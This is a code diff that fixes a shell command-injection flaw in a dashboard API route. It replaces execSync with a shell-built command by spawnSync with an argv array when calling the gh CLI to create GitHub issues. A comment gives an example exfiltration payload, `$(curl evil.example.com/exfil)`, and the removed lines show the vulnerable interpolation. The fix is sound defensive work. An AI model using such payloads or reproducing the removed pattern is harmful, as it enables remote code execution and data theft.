@@ -3,7 +3,7 @@ import { queryAll, withTransaction } from '@/lib/db';
 import { authenticateRequest, unauthorizedResponse } from '@/lib/auth';
 import { withErrorHandling } from '@/lib/errors';
 import { z } from 'zod';
-import { execSync } from 'child_process';
+import { spawnSync } from 'child_process';
 import { logger } from '@/lib/logger';
 
 // Issue report schema
@@ -34,9 +34,9 @@ const IssueReportSchema = z.object({
 // Issues always created in SkyNet repo; solutionRepo indicates where the PR/fix goes
 const ISSUES_REPO = 'AnilChinchawale/XDCNetOwn';
 
-const KNOWN_SOLUTIONS: Record<string, { 
+const KNOWN_SOLUTIONS: Record<string, {
   repo: string;  // repo where the fix/PR should go
-  description: string; 
+  description: string;
   files: string[];
   solutionCode?: string;
 }> = {
@@ -162,39 +162,79 @@ docker-compose up -d`,
   },
 };
 
+/**
+ * Create a GitHub issue via the `gh` CLI. Closes OPEA-344.
+ *
+ * Pre-fix this used `execSync` with a shell-interpolated command string.
+ * The `safeTitle` regex only escaped `"` and `` ` ``, missing `$(...)`
+ * command substitution and `${...}` parameter expansion. A title like
+ * `$(curl evil.example.com/exfil)` would execute during shell expansion,
+ * giving the requester full RCE on the dashboard server.
+ *
+ * The fix routes every argument through `spawnSync`'s argv array so the
+ * shell never parses any value — `gh` receives `--title $(payload)` as
+ * a literal string and refuses to interpret it. The body still goes via
+ * `--body-file` to keep the issue body out of any command-line entirely.
+ */
 function createGitHubIssue(
-  repo: string, 
-  title: string, 
-  body: string, 
+  repo: string,
+  title: string,
+  body: string,
   labels: string[]
 ): string | null {
+  const fs = require('fs');
+  const tmpBody = `/tmp/gh-issue-${Date.now()}-${process.pid}.md`;
+
   try {
-    const fs = require('fs');
-    const tmpBody = `/tmp/gh-issue-${Date.now()}.md`;
     fs.writeFileSync(tmpBody, body);
-    
-    // Try with labels first, fall back to no labels if they don't exist
-    const safeTitle = title.replace(/"/g, '\\"').replace(/`/g, '\\`').slice(0, 200);
-    let result: string;
-    try {
-      const labelFlag = labels.map(l => `-l "${l}"`).join(' ');
-      result = execSync(
-        `gh issue create --repo ${repo} --title "${safeTitle}" --body-file "${tmpBody}" ${labelFlag}`,
-        { timeout: 30000 }
-      ).toString().trim();
-    } catch {
-      // Retry without labels
-      result = execSync(
-        `gh issue create --repo ${repo} --title "${safeTitle}" --body-file "${tmpBody}"`,
-        { timeout: 30000 }
-      ).toString().trim();
+
+    // GitHub caps issue titles at 256 chars. Slice defensively; no need
+    // to escape any character because args are passed via argv, not
+    // through a shell.
+    const safeTitle = title.slice(0, 200);
+
+    const buildArgs = (withLabels: boolean): string[] => {
+      const args = [
+        'issue', 'create',
+        '--repo', repo,
+        '--title', safeTitle,
+        '--body-file', tmpBody,
+      ];
+      if (withLabels) {
+        for (const l of labels) {
+          args.push('-l', l);
+        }
+      }
+      return args;
+    };
+
+    // Try with labels first; fall back to no labels on non-zero exit
+    // (covers the "label doesn't exist on repo" failure mode the old
+    // execSync version handled via try/catch).
+    let r = spawnSync('gh', buildArgs(true), {
+      timeout: 30000,
+      encoding: 'utf-8',
+    });
+    if (r.status !== 0) {
+      r = spawnSync('gh', buildArgs(false), {
+        timeout: 30000,
+        encoding: 'utf-8',
+      });
     }
-    
-    try { fs.unlinkSync(tmpBody); } catch {}
-    return result;
+
+    if (r.status !== 0) {
+      logger.error(
+        `gh issue create failed: exit=${r.status} signal=${r.signal} stderr=${(r.stderr || '').slice(0, 500)}`
+      );
+      return null;
+    }
+
+    return (r.stdout || '').trim() || null;
   } catch (e) {
     logger.error('Failed to create GitHub issue:', e instanceof Error ? e : new Error(String(e)));
     return null;
+  } finally {
+    try { fs.unlinkSync(tmpBody); } catch {}
   }
 }
 
@@ -204,13 +244,13 @@ function formatGitHubIssueBody(
   solution: typeof KNOWN_SOLUTIONS[string] | undefined
 ): string {
   const diagnostics = issue.diagnostics || {};
-  
+
   let body = `## Automated Issue Report
 
-**Node:** ${issue.nodeName || issue.nodeId}  
-**IP:** ${nodeInfo?.ipv4 || 'Unknown'}  
-**Client Type:** ${diagnostics.clientType || nodeInfo?.client_type || 'Unknown'}  
-**Client Version:** ${diagnostics.clientVersion || nodeInfo?.client_version || 'Unknown'}  
+**Node:** ${issue.nodeName || issue.nodeId}
+**IP:** ${nodeInfo?.ipv4 || 'Unknown'}
+**Client Type:** ${diagnostics.clientType || nodeInfo?.client_type || 'Unknown'}
+**Client Version:** ${diagnostics.clientVersion || nodeInfo?.client_version || 'Unknown'}
 
 ---
 
@@ -283,7 +323,7 @@ async function postHandler(request: NextRequest) {
   // Parse and validate request body
   const body = await request.json();
   const validationResult = IssueReportSchema.safeParse(body);
-  
+
   if (!validationResult.success) {
     return NextResponse.json(
       { error: 'Invalid request body', details: validationResult.error.errors },
@@ -295,13 +335,13 @@ async function postHandler(request: NextRequest) {
 
   // Check for duplicates: same node_id + type + status open + last_seen within 24h
   const existingIssues = await queryAll(
-    `SELECT id, occurrence_count, status, github_issue_url 
-     FROM skynet.issues 
-     WHERE node_id = $1 
-       AND type = $2 
-       AND status = 'open' 
+    `SELECT id, occurrence_count, status, github_issue_url
+     FROM skynet.issues
+     WHERE node_id = $1
+       AND type = $2
+       AND status = 'open'
        AND last_seen > NOW() - INTERVAL '24 hours'
-     ORDER BY last_seen DESC 
+     ORDER BY last_seen DESC
      LIMIT 1`,
     [issue.nodeId, issue.type]
   );
@@ -309,9 +349,9 @@ async function postHandler(request: NextRequest) {
   // If duplicate found, update it
   if (existingIssues.length > 0) {
     const existing = existingIssues[0];
-    
+
     await queryAll(
-      `UPDATE skynet.issues 
+      `UPDATE skynet.issues
        SET occurrence_count = occurrence_count + 1,
            last_seen = NOW(),
            diagnostics = COALESCE($1, diagnostics)
@@ -334,8 +374,8 @@ async function postHandler(request: NextRequest) {
 
   // Get node info for context
   const nodeInfoResult = await queryAll(
-    `SELECT name, ipv4, client_type, client_version 
-     FROM skynet.nodes 
+    `SELECT name, ipv4, client_type, client_version
+     FROM skynet.nodes
      WHERE id = $1`,
     [issue.nodeId]
   );
@@ -346,8 +386,8 @@ async function postHandler(request: NextRequest) {
 
   // Insert new issue
   const insertResult = await queryAll(
-    `INSERT INTO skynet.issues 
-     (node_id, node_name, type, severity, title, description, diagnostics, 
+    `INSERT INTO skynet.issues
+     (node_id, node_name, type, severity, title, description, diagnostics,
       status, solution_description, solution_code, occurrence_count, first_seen, last_seen)
      VALUES ($1, $2, $3, $4, $5, $6, $7, 'open', $8, $9, 1, NOW(), NOW())
      RETURNING id`,
